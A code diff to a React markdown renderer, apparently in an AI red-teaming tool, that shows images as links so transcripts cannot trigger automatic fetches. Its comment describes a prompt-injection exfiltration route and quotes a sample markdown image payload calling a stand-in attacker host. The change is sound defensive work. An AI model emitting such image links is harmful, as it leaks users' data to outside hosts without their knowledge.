@@ -17,6 +17,18 @@ const components: Components = {
   a: ({ node, ...p }) => (
     <a className="text-primary underline underline-offset-2" target="_blank" rel="noreferrer" {...p} />
   ),
+  // Lamplighter: reports and transcripts carry text shaped by the target and the
+  // model. An <img> would make the operator's browser fetch its URL on open, so a
+  // prompt-injected "![x](https://attacker/?d=...)" could send data out with no
+  // click. Show the image as a link instead.
+  img: ({ src, alt }) =>
+    typeof src === "string" && src ? (
+      <a className="text-primary underline underline-offset-2" href={src} target="_blank" rel="noreferrer">
+        [image: {alt || src}]
+      </a>
+    ) : (
+      <span>[image{alt ? `: ${alt}` : ""}]</span>
+    ),
   hr: () => <hr className="my-2 border-border" />,
   blockquote: ({ node, ...p }) => (
     <blockquote className="my-1 border-l-2 border-border pl-2.5 text-muted-foreground" {...p} />
